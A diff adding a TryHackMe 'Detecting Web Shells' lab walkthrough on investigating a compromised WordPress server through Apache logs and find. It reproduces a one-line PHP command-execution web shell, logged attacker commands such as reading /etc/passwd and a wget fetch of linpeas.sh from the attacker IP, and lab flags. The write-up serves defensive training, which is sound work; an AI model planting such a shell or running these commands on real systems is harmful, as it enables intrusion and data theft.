@@ -3950,3 +3950,142 @@ Following **`tcp.stream eq 44`** reveals a `200 OK` (`gzip`) response on the **C
 * **Use Parameterized Queries:** Replace string-concatenated `LIKE` clauses with prepared statements and strict input validation.
 * **Enforce HTTPS & Strong Auth Controls:** Cleartext `HTTP/1.0` `POST` traffic exposes credentials and session cookies; pair TLS with rate limiting, MFA, and account lockouts against Hydra/FFUF bursts.
 * **Alerting & Log Monitoring:** Baseline `404` spikes per source IP and anomalous User-Agents (`FFUF`, `Hydra`) in SIEM/IDS rules.
+
+
+
+# TryHackMe — Detecting Web Shells Walkthrough
+
+## Overview
+Hands-on investigation of web shell deployment, usage, and detection on a compromised Linux/WordPress server. This walkthrough covers interacting with a live PHP web shell, hunting for recently created PHP files using `find`, triaging Apache access logs for reconnaissance and upload activity, and inspecting attacker artifacts in `/var/www/html/wordpress/wp-content/uploads`.
+
+* **Attacker IP:** `203.0.113.66` (with internal/secondary test requests from `192.168.1.10` and `192.168.1.2`)
+* **Web Shell Files:** `awebshell.php` (live demo), `shadyshell.php` (WordPress compromise)
+* **Room Completed:** 7 Tasks | 112 Points | 146-Day Streak
+* **Tools Used:** Firefox, `find`, `cat`, `grep`, `ls`
+
+---
+
+## 1. Interacting with a Live Web Shell (`awebshell.php`)
+Accessed the **Simple Web Shell** hosted at `http://10.48.169.172:8080/files/awebshell.php` to observe how attackers execute OS commands via URL query parameters (`?cmd=`):
+
+* **User Context:** `?cmd=whoami` → returned `www-data`
+* **Directory Listing:** `?cmd=ls` → revealed `awebshell.php` and `flag.txt`
+* **File Read:** `?cmd=cat+flag.txt` → retrieved `THM{W3b_Sh3ll_Usag3}`
+
+![Web shell whoami]
+<img width="1366" height="647" alt="1 1" src="https://github.com/user-attachments/assets/2428d718-b5ef-4b82-91f7-ebabc34870e5" />
+
+![Web shell ls]
+<img width="1366" height="647" alt="1 2" src="https://github.com/user-attachments/assets/60691cb9-91a4-4ba8-b222-dc5adc3e4e57" />
+
+![Web shell flag]
+<img width="1366" height="647" alt="1 3" src="https://github.com/user-attachments/assets/7ebffad3-5dfa-4993-9696-3369046c64bc" />
+
+---
+
+## 2. File System Hunting with `find`
+Searched `/var/www` for PHP files created within a specific timeframe (`2025-07-01` to `2025-08-01`) to narrow down suspicious scripts:
+
+```bash
+find /var/www -type f -name "*.php" -newerct "2025-07-01" ! -newerct "2025-08-01"
+```
+
+* Returned WordPress theme and core PHP files under `/var/www/html/wordpress/wp-content/themes/twentytwentyone/` along with `wp-comments-post.php`, `xmlrpc.php`, and `wp-signup.php`.
+
+![Find PHP files command]
+<img width="1366" height="647" alt="2 1" src="https://github.com/user-attachments/assets/52303669-f5c1-490e-904c-732c40a5ffbf" />
+
+![Find PHP files output]
+<img width="1366" height="647" alt="2 2" src="https://github.com/user-attachments/assets/7fe26773-2e57-4f19-973d-a8a8048fa55e" />
+
+---
+
+## 3. Apache Access Log Triage (`/var/log/apache2/access.log`)
+Investigated `/var/log/apache2/access.log` to trace reconnaissance, file upload, and post-exploitation command execution:
+
+* **Baseline Traffic:** Legitimate WordPress browsing (`200` and `301` responses) from `192.168.1.10` (Firefox/128.0) and `192.168.1.2` (Chrome/137.0.0.0).
+* **Directory Enumeration (`404` Spikes):**
+  ```bash
+  cat /var/log/apache2/access.log | grep "404"
+  ```
+  * Revealed automated scanning from `203.0.113.66` using the **`ashadyagent/1.1`** User-Agent against paths like `/dev`, `/wp-admin`, `/themes`, `/config`, `/db_backup`, `/adminer`, `/hidden`, `/secret`, `/shell`, and `/admin-panel`.
+* **Successful `200` Requests & Upload Form Discovery:**
+  ```bash
+  cat /var/log/apache2/access.log | grep "200"
+  ```
+  * Showed `203.0.113.66` (`ashadyagent/1.1`) reaching `/wordpress/wp-content/uploads/` and `/wordpress/wp-content/uploads/upload_form.php`.
+* **Web Shell Upload (`POST`):**
+  ```bash
+  cat /var/log/apache2/access.log | grep "POST"
+  ```
+  * Isolated the upload event from `203.0.113.66` (`curl/8.14.1`):
+    ```text
+    POST /wordpress/wp-content/uploads/upload_form.php?file=shadyshell.php HTTP/1.1 200
+    ```
+* **Command Execution Trace (`shadyshell.php` & `cmd=`):**
+  ```bash
+  cat /var/log/apache2/access.log | grep "shadyshell.php"
+  cat /var/log/apache2/access.log | grep "cmd="
+  ```
+  * Logged attacker commands executed via `?cmd=`:
+    * `whoami`
+    * `id`
+    * `uname -a`
+    * `ls -la /home`
+    * `cat /etc/passwd` (also observed from `192.168.1.10`)
+    * `wget http://203.0.113.66:8000/linpeas.sh`
+
+![Apache access.log baseline]
+<img width="1366" height="647" alt="3 1" src="https://github.com/user-attachments/assets/8cf8454d-362d-4085-9dfa-65cd7e9593e3" />
+
+![Apache access.log 404 grep]
+<img width="1366" height="647" alt="3 2" src="https://github.com/user-attachments/assets/d5445193-dfa1-4e1a-9834-3106895ed7d7" />
+
+![Apache access.log 200 grep]
+<img width="1366" height="647" alt="3 3" src="https://github.com/user-attachments/assets/ea20064a-15f7-4ebc-8cf8-02dc622f89da" />
+
+![Apache access.log upload_form]
+<img width="1366" height="647" alt="3 4" src="https://github.com/user-attachments/assets/dde52b49-43ca-4428-8c1b-6fdec42772ac" />
+
+![Apache access.log POST grep]
+<img width="1366" height="647" alt="3 5" src="https://github.com/user-attachments/assets/11a6e006-faea-4a35-8ee9-0fc8e2c2086c" />
+
+![Apache access.log shadyshell.php grep]
+<img width="1366" height="647" alt="3 6" src="https://github.com/user-attachments/assets/e5010faa-5e99-4954-9446-55479634adeb" />
+
+![Apache access.log cmd= grep]
+<img width="1366" height="647" alt="3 7" src="https://github.com/user-attachments/assets/7cfd3477-abe2-42ce-9ce3-7c98083771dc" />
+
+---
+
+## 4. Artifact Inspection & Room Completion
+Navigated to `/var/www/html/wordpress/wp-content/uploads` to inspect the dropped files:
+
+```bash
+cd /var/www/html/wordpress/wp-content/uploads
+ls
+cat linpeas.sh
+cat shadyshell.php
+```
+
+* **Files Found:** `2025/`, `customerinfo.pdf`, `linpeas.sh`, `pic1.png`, `pic2.png`, `shadyshell.php`.
+* **`linpeas.sh`:** Contains placeholder text (`this is not a real linpeas privesc script`).
+* **`shadyshell.php`:** Simple command-execution shell:
+  ```php
+  <?php system($_GET['cmd']); ?>
+  ```
+  Includes the comment flag: `THM{W3b_Sh3ll_Int3rnals}`.
+
+![Uploads folder artifact inspection]
+<img width="1366" height="647" alt="3 8" src="https://github.com/user-attachments/assets/7981b9ba-dc88-41b1-8fc6-1951fab94b16" />
+
+![TryHackMe Detecting Web Shells completed]
+<img width="1366" height="647" alt="4" src="https://github.com/user-attachments/assets/87c3ff13-2eb2-46d7-83be-0139ea255179" />
+
+
+---
+
+## Key Takeaways & Defensive Recommendations
+* **Restrict Upload Directories:** Disable PHP execution inside writable upload paths (e.g., `/wp-content/uploads/`) via Apache/Nginx configuration.
+* **Monitor Web Logs for Anomalies:** Alert on suspicious User-Agents (`ashadyagent`, `curl`), bursts of `404` responses, `POST` requests to upload scripts, and query strings containing `cmd=`, `whoami`, `cat /etc/passwd`, or `wget`.
+* **Audit File Integrity:** Regularly check web roots for newly created or modified `.php` files using `find` or File Integrity Monitoring (FIM).
